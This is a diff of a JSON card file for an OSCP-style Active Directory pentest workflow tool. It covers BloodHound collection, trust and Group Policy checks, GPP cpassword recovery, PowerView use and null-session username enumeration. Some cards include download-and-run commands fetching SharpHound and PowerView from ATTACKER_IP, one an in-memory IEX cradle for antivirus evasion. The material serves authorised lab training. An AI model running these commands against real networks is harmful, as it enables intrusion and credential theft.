-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "NetExec",
-    "url": "https://github.com/Pennyw0rth/NetExec"
-   },
-   {
-    "label": "smbmap",
-    "url": "https://github.com/ShawnDEvans/smbmap"
-   },
-   {
-    "label": "Impacket",
-    "url": "https://github.com/fortra/impacket"
-   }
-  ],
-  "guides": [
-   {
-    "title": "SYSVOL & NETLOGON are DC-only shares",
-    "text": "SYSVOL and NETLOGON exist ONLY on Domain Controllers (the replicated GPO/script shares) and they ALWAYS exist on a DC — auto-created, required by AD — so hardcoding those names is safe. A member/workstation has neither (//<member>/SYSVOL = NT_STATUS_BAD_NETWORK_NAME), so point them at the DC ($DC_IP). CUSTOM shares vary per box — never hardcode those: list them first with --shares, then spider the interesting ones."
-   }
-  ]
- },
- {
   "id": "v3-ad-1",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "BloodHound — collect & analyze",
-  "description": "Collect the graph with bloodhound-python (-c All), import into the GUI, then run the key queries below to find the shortest path to Domain Admin. Any valid domain user collects the full directory graph — a higher-priv cred adds nothing there. What DOES improve with privilege: Session + LocalAdmin edges (who's logged in / admin where), so re-collect those each time you gain local admin.",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 9,
+  "env": "kali",
+  "title": "BloodHound collection and relationship analysis",
+  "objective": "Collect the domain graph and read the shortest path from what you hold to Domain Admin.",
+  "description": "Moved early: ten minutes in the graph routinely saves an hour of guessing which host to attack next. Collect as your validated user, then re-collect later as any account you gain.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "DC reachable by name and clock synced (step 3)",
+    "need": "dc"
+   }
+  ],
   "commands": [
    {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All",
-    "explanation": "Collect BloodHound data remotely — no access to Windows host needed"
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "Collects the graph from Kali and writes a zip ready to upload"
+   }
+  ],
+  "expected": "Progress lines per collection method, then a zip such as 20261125_bloodhound.zip. Some methods reporting partial or failed collection is normal for a non-privileged account.",
+  "interpretation": "-c All asks for every collection method; it does not guarantee you receive every relationship. As an ordinary domain user you reliably get objects, group memberships, ACLs and trusts, while session and local-group data depend on remote access to each host and will often be incomplete. Collecting again with higher privileges improves more than sessions and local admins — it can also expose LAPS readability, GMSA password reads, certificate templates and ACLs your first pass could not see. So treat an early graph as a partial map and re-collect after every privilege gain. Load the zip, then mark your own user as Owned before reading any path.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Graph collected, uploaded, and a path to higher privilege identified"
+   },
+   {
+    "set": "done_none",
+    "when": "Graph collected and analysed, and no path exists from your current account — re-collect after the next credential"
+   },
+   {
+    "set": "blocked",
+    "when": "Collection fails against the DC — check name resolution, clock skew and that LDAP is reachable"
+   }
+  ],
+  "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. Check which one you have before collecting.",
+  "alternatives": [
+   {
+    "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
+    "explanation": "BloodHound CE: starts the stack, then browse http://localhost:8080 and upload the zip under Administration → File Ingest",
+    "note": "CE path. Default credential is admin with a password printed in the container log on first run."
+   },
+   {
+    "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "CE-specific collector, if your distribution ships it separately from bloodhound-python"
+   },
+   {
+    "cmd": "neo4j console   # then, in another terminal: bloodhound",
+    "explanation": "LEGACY BloodHound 4.x only: start neo4j, launch the desktop GUI, drag the zip in",
+    "note": "Legacy path. Do not mix legacy zips into CE or vice versa."
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/SharpHound.exe C:\\Windows\\Temp\\sh.exe && C:\\Windows\\Temp\\sh.exe -c All",
-    "explanation": "[WIN] SharpHound from a compromised Windows host"
+    "explanation": "Collect from a Windows foothold instead — gets session data a remote collector cannot",
+    "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds."
    },
    {
-    "cmd": "neo4j console",
-    "explanation": "Start BloodHound database on attacker"
-   },
-   {
-    "cmd": "bloodhound",
-    "explanation": "Launch BloodHound GUI — import .zip files, check 'Shortest Paths to Domain Admins'"
-   },
-   {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip && echo 'BloodHound data collected. Key queries to run:' && echo '1. Find Shortest Paths to Domain Admins' && echo '2. Find Kerberoastable Users' && echo '3. Find AS-REP Roastable Users' && echo '4. Show DCSync Rights' && echo '5. Find Computers Where Domain Users Are Local Admin'",
-    "explanation": "SMART: collect + print the 5 most important BloodHound queries to run immediately after import — your AD attack plan in 30 seconds"
-   },
-   {
-    "cmd": "bloodhound-python -u user -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
-    "explanation": "Re-run after you get local admin on a box — the ONLY data better creds improve (HasSession / AdminTo edges → the path to DA)"
-   },
-   {
-    "cmd": "MATCH (n:User),(m:Group {name:'DOMAIN ADMINS@DOMAIN.LOCAL'}),p=shortestPath((n)-[*1..]->(m)) RETURN p",
-    "explanation": "Shortest path to Domain Admins from any user — your primary attack path"
-   },
-   {
-    "cmd": "MATCH (u:User {hasspn:true}) RETURN u.name,u.serviceprincipalnames",
-    "explanation": "Kerberoastable accounts — service accounts often have weak passwords"
-   },
-   {
-    "cmd": "MATCH (u:User {dontreqpreauth:true}) RETURN u.name",
-    "explanation": "AS-REP roastable accounts — no credentials needed to attack"
-   },
-   {
-    "cmd": "MATCH p=(u:User)-[:MemberOf*1..]->(g:Group)-[:GenericAll|GenericWrite|Owns|WriteDacl|WriteOwner|ForceChangePassword]->(t) RETURN p",
-    "explanation": "ACL abuse paths — users with dangerous permissions on other objects"
-   },
-   {
-    "cmd": "MATCH (c:Computer {unconstraineddelegation:true}) RETURN c.name",
-    "explanation": "Unconstrained delegation computers — print spooler trick for TGT capture"
-   },
-   {
-    "cmd": "MATCH p=(u:User)-[:CanPSRemote|CanRDP]->(c:Computer) RETURN u.name,c.name",
-    "explanation": "Users with remote access to computers — potential lateral movement"
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "explanation": "Re-collect only the host-dependent methods after you gain admin somewhere"
    }
   ],
   "links": [
@@ -9299,26 +9556,87 @@
   ]
  },
  {
-  "id": "v3-ade-4",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Domain trust enumeration",
-  "description": "If the domain trusts another domain you may be able to pivot across it. Run the KALI-side commands (nxc, ldapsearch) immediately with your domain cred. The nltest and PowerView commands run on a compromised domain-joined WINDOWS host — and PowerView must be imported first (see the PowerView / SharpView step for loading PowerView.ps1).",
+  "id": "v4-ad-10-review",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 10,
+  "env": "either",
+  "title": "Consolidate findings and decide the next move",
+  "objective": "Stop enumerating. Establish what you actually know, what is still assumed, and what the single best next action is.",
+  "description": "A review gate, not a command. The failure mode this phase exists to prevent is enumerating in circles while an obvious path sits unread in your own notes.",
+  "prereqs": [
+   {
+    "text": "Steps 1–9 either completed or consciously marked not applicable"
+   }
+  ],
   "commands": [
    {
-    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local -M enum_trusts",
-    "explanation": "[KALI] NetExec trust enumeration — run straight from Kali with your cred (queries the DC)"
+    "cmd": "Open the ◈ Findings page and read the AD overview",
+    "explanation": "Hosts, DC, services, validated credentials, accessible resources and outstanding checks in one view"
+   }
+  ],
+  "expected": "A clear statement you can say out loud: which hosts exist, which is the DC, which credentials are validated where, what you can read, and which checks returned nothing.",
+  "interpretation": "Separate confirmed facts from assumptions. \"The credential works on the DC\" is confirmed if you saw a [+]. \"This service account is privileged\" is an assumption until you have read the group membership. Anything unverified either becomes a check you run now, or an assumption you write down and stop relying on. If every check is complete and nothing points forward, go to step 11 for the conditional checks, then step 13.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A specific next action identified, with the evidence behind it recorded"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'CN=System,DC=domain,DC=local' '(objectClass=trustedDomain)' trustPartner trustDirection",
-    "explanation": "[KALI] LDAP trust query — trustDirection: 0=disabled, 1=inbound, 2=outbound, 3=bidirectional"
+    "set": "review",
+    "when": "No path forward yet — work step 11, then re-read this page"
+   }
+  ],
+  "tools": [],
+  "links": []
+ },
+ {
+  "id": "v3-ade-4",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 11,
+  "env": "kali",
+  "title": "Conditional: domain trusts",
+  "objective": "Determine whether this domain trusts another that is in scope.",
+  "conditional": {
+   "when": "the assigned target list spans more than one domain or forest, or BloodHound shows a trust edge. A single-domain OSCP AD set does not need this."
+  },
+  "description": "Trusts only matter if there is somewhere else to go. In the standard three-host OSCP AD set there usually is not.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M enum_trusts",
+    "explanation": "Enumerates trust relationships from the DC"
+   }
+  ],
+  "expected": "A list of trusted domains with direction and transitivity, or no output at all if the domain trusts nothing.",
+  "interpretation": "No trusts is the normal and expected answer in a single-domain lab — that is a complete check with no findings, not a failure. An inbound or bidirectional trust to a domain in your assigned scope is a genuine pivot opportunity; a trust to something outside your scope is out of bounds and must not be touched.",
+  "decision": [
+   {
+    "set": "done_none",
+    "when": "No trusts, or none inside the assigned scope — check complete"
+   },
+   {
+    "set": "done_find",
+    "when": "An in-scope trust exists and is recorded"
+   },
+   {
+    "set": "na",
+    "when": "Single-domain target set — this check does not apply"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'CN=System,DC=domain,DC=local' '(objectClass=trustedDomain)'",
+    "explanation": "Reads the trustedDomain objects directly"
    },
    {
     "cmd": "nltest /domain_trusts /all_trusts",
-    "explanation": "[WINDOWS foothold] native Windows, no import needed — run in any cmd/PowerShell shell on a domain-joined box"
-   },
-   {
-    "cmd": ". .\\PowerView.ps1; Get-DomainTrust",
-    "explanation": "[WINDOWS foothold + PowerView] dot-source PowerView.ps1 first (get it from the PowerView step, transfer via File Transfers), then enumerate trust direction/type/attributes"
+    "explanation": "From a Windows foothold — built in, no tooling required",
+    "note": "Windows host only."
    }
   ],
   "links": [
@@ -9358,25 +9676,55 @@
  },
  {
   "id": "v3-ade-7",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Group Policy enumeration",
-  "description": "GPOs can contain scheduled tasks, startup scripts, drive mappings, and password policies. Enumerate GPO permissions — writable GPOs are an escalation vector.",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 11,
+  "env": "kali",
+  "title": "Conditional: Group Policy and SYSVOL secrets",
+  "objective": "Find credentials left in Group Policy, and GPOs you can modify.",
+  "conditional": {
+   "when": "you can read SYSVOL, or BloodHound shows a writable GPO. Skip it if SYSVOL is unreadable."
+  },
+  "description": "The high-value, low-effort part is the GPP cpassword check — an AES key Microsoft published, so any cpassword you find is trivially decryptable.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "SYSVOL readable on the DC (step 6)",
+    "need": "dc"
+   }
+  ],
   "commands": [
    {
-    "cmd": "Get-DomainGPO | Select-Object displayname,gpcfilesyspath",
-    "explanation": "[WIN · PowerView] PowerView: list all GPOs with their SYSVOL paths"
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local -M gpp_autologin -M gpp_password",
+    "explanation": "Hunts both GPP autologon credentials and cpassword values in SYSVOL"
+   }
+  ],
+  "expected": "A decrypted credential, or no output. No output means SYSVOL held no GPP secrets.",
+  "interpretation": "A recovered cpassword is a working credential — validate it (step 4) and then re-run the workflow from step 4 as that identity. No GPP secrets is the common case on a patched domain and is a complete check. Writable GPO permissions are an escalation route, but confirm them in BloodHound rather than inferring from file ACLs.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credential recovered from Group Policy — validate it and loop to step 13"
    },
    {
-    "cmd": "Get-DomainGPO | Get-DomainObjectAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'WriteProperty|WriteDacl|WriteOwner|GenericAll|GenericWrite'}",
-    "explanation": "[WIN · PowerView] PowerView: find GPOs you can modify — GPO abuse path"
+    "set": "done_none",
+    "when": "SYSVOL searched, no GPP secrets present — check complete"
    },
    {
-    "cmd": "ls '\\\\domain.local\\SYSVOL\\domain.local\\Policies\\' -Recurse | Select-String -Pattern 'cpassword|password|credential'",
-    "explanation": "Search all GPO files for credentials (PowerShell from Windows host)"
+    "set": "na",
+    "when": "SYSVOL not readable with the credentials you hold"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "grep -rniE 'cpassword' ./SYSVOL/ 2>/dev/null",
+    "explanation": "Manual search of a SYSVOL copy you already downloaded in step 6"
    },
    {
-    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local -M gpp_autologin",
-    "explanation": "Check for autologon credentials in Group Policy Preferences"
+    "cmd": "gpp-decrypt <cpassword-value>",
+    "explanation": "Decrypts a cpassword string you found by hand"
    }
   ],
   "links": [
@@ -9402,21 +9750,47 @@
  },
  {
   "id": "v3-ade-8",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Machine Account Quota check",
-  "description": "ms-DS-MachineAccountQuota (default: 10) allows any domain user to create machine accounts. This is required for RBCD attacks. Check it early — if it's 0, RBCD is blocked.",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 11,
+  "env": "kali",
+  "title": "Conditional: Machine Account Quota",
+  "objective": "Read the configured machine-account quota, for attacks that need to create a computer account.",
+  "conditional": {
+   "when": "you are specifically considering RBCD or a shadow-credentials style attack that requires creating a computer account. It is not a routine enumeration step."
+  },
+  "description": "Worth a single command when the graph suggests delegation abuse, and worth skipping otherwise.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   }
+  ],
   "commands": [
    {
     "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M maq",
-    "explanation": "Check Machine Account Quota via NetExec — shows remaining quota"
+    "explanation": "Reads the ms-DS-MachineAccountQuota attribute from the domain object"
+   }
+  ],
+  "expected": "A single value, commonly MachineAccountQuota: 10 (the default) or 0 on a hardened domain.",
+  "interpretation": "ms-DS-MachineAccountQuota is the configured number of computer accounts a non-privileged user is permitted to create. It is a quota, not a remaining allowance — the value tells you the configured limit, and nothing about how many have already been created or how many you have left. A value of 0 means you cannot create a NEW computer account, but it does not categorically prevent RBCD: that attack needs control of some principal with an SPN, which can equally be an existing computer account you already own, or any object whose msDS-AllowedToActOnBehalfOfOtherIdentity you can write. So read 0 as \"this particular route is closed\", not \"delegation abuse is impossible\".",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Quota is non-zero — creating a computer account is available if you need it"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=domain)' ms-DS-MachineAccountQuota",
-    "explanation": "LDAP query for MachineAccountQuota — 10 = default, 0 = RBCD blocked"
+    "set": "done_none",
+    "when": "Quota is 0 — note it and look for an existing principal you control instead"
    },
    {
-    "cmd": "Get-DomainObject -Identity 'DC=domain,DC=local' -Properties ms-DS-MachineAccountQuota",
-    "explanation": "[WIN · PowerView] PowerView: check quota from domain-joined host"
+    "set": "na",
+    "when": "Not pursuing a delegation-based attack"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' -s base 'ms-DS-MachineAccountQuota'",
+    "explanation": "Reads the attribute directly from the domain object"
    }
   ],
   "links": [
@@ -9446,53 +9820,76 @@
  },
  {
   "id": "v3-ad-2a",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "PowerView / SharpView enumeration",
-  "description": "PowerView is a PowerShell AD-recon toolkit (part of PowerSploit) — deep domain enumeration (users, groups, ACLs, trusts, shares, delegation) run from a compromised domain-joined WINDOWS host, NOT from Kali. It already ships with Kali; you transfer it to the target, bypass the execution policy, and DOT-SOURCE it. Most of what you'd use it for is also doable from Kali with nxc ldap / BloodHound — reach for PowerView when you already have a Windows shell.",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 12,
+  "env": "windows",
+  "title": "Windows-host enumeration from a foothold",
+  "objective": "Enumerate the domain from inside, using the access a Windows session gives you that a remote Kali tool cannot.",
+  "conditional": {
+   "when": "you already hold an interactive session on an authorised lab Windows host. There is nothing to do here until then."
+  },
+  "description": "PowerView and SharpView run on the host, in your session, which is why they see session and token data that remote collection misses. This phase lives here, after the Kali-side workflow, because it is gated on access you may not have yet.",
+  "prereqs": [
+   {
+    "text": "An interactive shell on an authorised lab Windows host"
+   },
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   }
+  ],
   "commands": [
    {
-    "cmd": "cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 ~/evil/",
-    "explanation": "[KALI, one-time prep] stage PowerView in your ~/evil tool folder if it isn't already — it ships with Kali at this path (alongside SharpView, winPEAS, mimikatz, nc.exe)"
-   },
-   {
-    "cmd": "copy \\\\tsclient\\evil\\PowerView.ps1 .",
-    "explanation": "[WIN via RDP] if you RDP'd with ~/evil shared (xfreerdp /drive:evil,$HOME/evil), copy it straight off the tsclient drive — same as grabbing the Ligolo agent"
-   },
-   {
-    "cmd": "python3 -m http.server 80 --directory ~/evil   # then on target: certutil -urlcache -f http://ATTACKER_IP/PowerView.ps1 PowerView.ps1",
-    "explanation": "[KALI->WIN via HTTP] or serve your whole ~/evil folder and pull PowerView over HTTP (no RDP share needed)"
-   },
-   {
     "cmd": "powershell -ep bypass\n. .\\PowerView.ps1",
-    "explanation": "[WIN target] bypass execution policy, then DOT-SOURCE it (. .\\ loads the functions — use this, not Import-Module)"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PowerView.ps1'); Get-DomainUser | select samaccountname,description\"",
-    "explanation": "[WIN target] IN-MEMORY load from your ~/evil HTTP server — nothing on disk (better vs AV). Same cradle works for any .ps1 in ~/evil"
+    "explanation": "Loads PowerView in the current session — everything below is a PowerView cmdlet"
    },
    {
     "cmd": "Get-DomainUser -Properties samaccountname,description | fl",
-    "explanation": "[WIN · PowerView] Users + descriptions — passwords get left in descriptions on OSCP boxes. First thing to check"
+    "explanation": "User inventory with descriptions, read with your session token"
+   }
+  ],
+  "expected": "PowerView loads with no output, then each cmdlet returns objects. An error about execution policy means the -ep bypass was dropped.",
+  "interpretation": "Treat what you see here as authoritative for the current host and session, and as a useful cross-check for the LDAP inventory from step 7. If Defender removes PowerView.ps1 on write, run it from memory with the download-string form in Alternatives. Findings here feed back into step 13.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Enumerated from the foothold and new objects or ACLs recorded"
+   },
+   {
+    "set": "na",
+    "when": "No Windows foothold yet — revisit after initial access"
+   }
+  ],
+  "install": "PowerView ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 but must be transferred to the target. SharpView is a separate compiled .NET port and is not in Kali — download a release build yourself.",
+  "alternatives": [
+   {
+    "cmd": "cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 ~/evil/",
+    "explanation": "Stages PowerView from the Kali copy into your transfer directory"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\PowerView.ps1 .",
+    "explanation": "Pulls it over the RDP share from inside the session"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PowerView.ps1'); Get-DomainUser\"",
+    "explanation": "Runs PowerView from memory, never writing the file to disk — use when AV deletes it"
    },
    {
     "cmd": "Get-DomainGroupMember 'Domain Admins' -Recurse",
-    "explanation": "[WIN · PowerView] Who's actually Domain Admin (recurse catches nested groups) — your end target"
+    "explanation": "CURRENT membership of Domain Admins — the honest check that adminCount cannot give you"
    },
    {
-    "cmd": "Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner|ForceChangePassword'}",
-    "explanation": "[WIN · PowerView] THE OSCP ACL-abuse finder — every dangerous right across the domain (GenericAll etc.). This is why you'd use PowerView over nxc"
+    "cmd": "Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner'}",
+    "explanation": "Abusable ACLs across the domain"
    },
    {
     "cmd": "Find-DomainShare -CheckShareAccess",
-    "explanation": "[WIN · PowerView] Readable shares across the domain — scripts/configs with creds"
-   },
-   {
-    "cmd": "Get-DomainComputer -Properties dnshostname,operatingsystem | fl",
-    "explanation": "[WIN · PowerView] Every domain computer + OS — map the other boxes in the set"
+    "explanation": "Shares reachable from this host that you can actually read"
    },
    {
     "cmd": ".\\SharpView.exe Get-DomainUser -Properties samaccountname,description",
-    "explanation": "[WIN · SharpView] SharpView = compiled C# port, same cmdlets, avoids PowerShell logging. NOT on stock Kali — grab dmchell/SharpView in prep"
+    "explanation": "Compiled equivalent for when PowerShell is locked down",
+    "note": "Not in Kali — fetch a SharpView release build separately."
    }
   ],
   "links": [
@@ -9527,38 +9924,107 @@
   ]
  },
  {
-  "id": "v3-ade-1",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Unauthenticated enum — fallback (grab more usernames)",
-  "description": "In the OSCP AD set you're GIVEN a cred, so this is a fallback — reach for it if your cred is weak, gets locked, or you want a bigger username list for spraying. Before you even have credentials, check what's exposed. Null sessions, anonymous LDAP, and Kerberos user enum all work without creds and can find usernames for password spraying.",
+  "id": "v4-ad-13-reenum",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 13,
+  "env": "kali",
+  "title": "Re-enumerate on every new credential or host",
+  "objective": "Treat each new identity as a new starting point and run the workflow again as that identity.",
+  "description": "The step people skip. A second credential does not just unlock one more box — it changes the answer to almost every check you have already run.",
+  "prereqs": [
+   {
+    "text": "A newly obtained credential, hash, ticket or host"
+   }
+  ],
   "commands": [
    {
-    "cmd": "nmap -p 389 --script ldap-rootdse $DC_IP",
-    "explanation": "LDAP rootDSE fingerprint — reveals exact domain DN, forest name, DC hostname and functional levels without credentials"
+    "cmd": "Add the new credential to Loot, set it active, then re-run steps 4 → 9",
+    "explanation": "Every command on every card refills with the new identity automatically"
    },
    {
-    "cmd": "nxc smb $DC_IP -u '' -p '' --shares",
-    "explanation": "Null session share enumeration — sometimes lists readable shares"
+    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "explanation": "Re-collect the graph as the new identity — new privileges reveal relationships the first pass could not see"
+   }
+  ],
+  "expected": "Different results from the same commands: shares that were denied now readable, hosts that refused you now answering, new BloodHound edges.",
+  "interpretation": "Re-run in this priority order: credential validation (4), host and admin rights (5), shares (6), then BloodHound (9). Those four change the most with identity. If a new credential reveals nothing new anywhere, record that — it genuinely narrows the remaining options rather than leaving the question open.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Re-enumeration as the new identity produced new access or new findings"
    },
+   {
+    "set": "done_none",
+    "when": "Re-enumerated and the new identity grants nothing further — a complete check"
+   },
+   {
+    "set": "na",
+    "when": "No new credential or host since the last pass"
+   }
+  ],
+  "tools": [],
+  "links": []
+ },
+ {
+  "id": "v3-ade-1",
+  "phase": "AD Set: Unauthenticated Fallback",
+  "step": 1,
+  "env": "kali",
+  "title": "Unauthenticated enumeration — fallback only",
+  "objective": "Extract domain information without a working credential.",
+  "conditional": {
+   "when": "you have no valid credential: it was never issued, it is locked out, or it has expired. The OSCP AD set gives you a credential, so this is a fallback, not part of the main path."
+  },
+  "description": "Kept as its own workflow deliberately. It is not step zero of the assume-breach path — reach for it only when the authenticated path is unavailable.",
+  "prereqs": [
+   {
+    "text": "A reachable domain controller",
+    "need": "target"
+   }
+  ],
+  "commands": [
    {
     "cmd": "nxc smb $DC_IP -u '' -p '' --rid-brute 10000",
-    "explanation": "RID cycling: enumerate users with null session up to RID 10000"
+    "explanation": "Null-session RID cycling — the most reliable way to get a username list with no credential"
+   }
+  ],
+  "expected": "A numbered list of SIDs mapped to account names, or STATUS_ACCESS_DENIED if null sessions are refused.",
+  "interpretation": "Access denied here is the normal result on a modern domain and tells you null sessions are disabled — a complete check, not a broken command. A returned username list is valuable for AS-REP roasting and, carefully, for spraying. Read the password policy before any spray; locking the one credential you were given turns a fallback into a dead end.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Usernames recovered without credentials"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -b '' -s base namingContexts",
-    "explanation": "Anonymous LDAP: discover base DN without credentials"
+    "set": "done_none",
+    "when": "Null and anonymous access refused throughout — complete, nothing available"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -b 'DC=domain,DC=local' '(objectClass=person)' sAMAccountName 2>/dev/null | grep sAMAccountName",
-    "explanation": "Anonymous LDAP user dump — works if anonymous bind is enabled"
+    "set": "na",
+    "when": "You hold a valid credential — use the main workflow instead"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $DC_IP -u '' -p '' --shares",
+    "explanation": "Null-session share listing"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u guest -p '' --rid-brute 10000",
+    "explanation": "Guest account instead of a true null session — sometimes permitted where null is not"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -b 'DC=domain,DC=local' '(objectClass=person)' sAMAccountName",
+    "explanation": "Anonymous LDAP read — rarely allowed, instant win when it is"
    },
    {
     "cmd": "kerbrute userenum -d domain.local --dc $DC_IP /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 50",
-    "explanation": "Kerberos user enum: valid usernames without any credentials (fast, stealthy)"
+    "explanation": "Validates usernames via Kerberos pre-auth without logging failed logons",
+    "note": "kerbrute is not in stock Kali — install it from the ropnop releases page."
    },
    {
-    "cmd": "mkdir -p scans && enum4linux-ng $DC_IP -A 2>/dev/null | tee scans/enum4linux.txt",
-    "explanation": "Comprehensive null session enum: users, shares, groups, password policy"
+    "cmd": "enum4linux-ng $DC_IP -A",
+    "explanation": "Broad legacy enumeration wrapper — useful on older targets"
    }
   ],
   "links": [
@@ -9591,6 +10057,146 @@
     "url": "https://www.hackingarticles.in/ad-recon-kerberos-username-bruteforce/"
    }
   ]
+ },
+ {
+  "id": "v3-ade-3",
+  "phase": "Reference: AD Enumeration Tooling",
+  "env": "kali",
+  "title": "windapsearch — alternative LDAP enumerator",
+  "objective": "Reach the same LDAP information as step 7 through a different tool, when nxc or ldapsearch is unavailable or unhelpful.",
+  "description": "Demoted from the main workflow in V4: it duplicates what step 7 already does with nxc and ldapsearch, and it is not installed on Kali by default. Kept here because its named queries are genuinely convenient.",
+  "prereqs": [
+   {
+    "text": "Credential validated (main workflow step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "windapsearch installed — see below"
+   }
+  ],
+  "install": "Not in stock Kali. Install before the exam: sudo apt install -y python3-ldap python3-dnspython && git clone https://github.com/ropnop/windapsearch ~/tools/windapsearch",
+  "commands": [
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --privileged-users",
+    "explanation": "Members of the privileged groups, resolved recursively"
+   }
+  ],
+  "expected": "A list of accounts per privileged group, or an empty result for a group with no members beyond the defaults.",
+  "interpretation": "Cross-check against step 7 rather than replacing it. Where this tool and nxc disagree, prefer reading the group object directly — that is the ground truth for current membership.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Privileged accounts enumerated and recorded"
+   },
+   {
+    "set": "na",
+    "when": "Step 7 already answered this — no need to run a third tool"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --da",
+    "explanation": "Domain Admins specifically"
+   },
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --computers",
+    "explanation": "Computer accounts with OS detail"
+   },
+   {
+    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --unconstrained-computers",
+    "explanation": "Hosts trusted for unconstrained delegation"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "windapsearch",
+    "url": "https://github.com/ropnop/windapsearch"
+   },
+   {
+    "label": "ldapdomaindump",
+    "url": "https://github.com/dirkjanm/ldapdomaindump"
+   }
+  ],
+  "guides": [
+   {
+    "label": "AD User Enumeration Guide",
+    "url": "https://www.hackingarticles.in/active-directory-user-enumeration-a-comprehensive-guide/"
+   },
+   {
+    "title": "windapsearch not found? Use nxc",
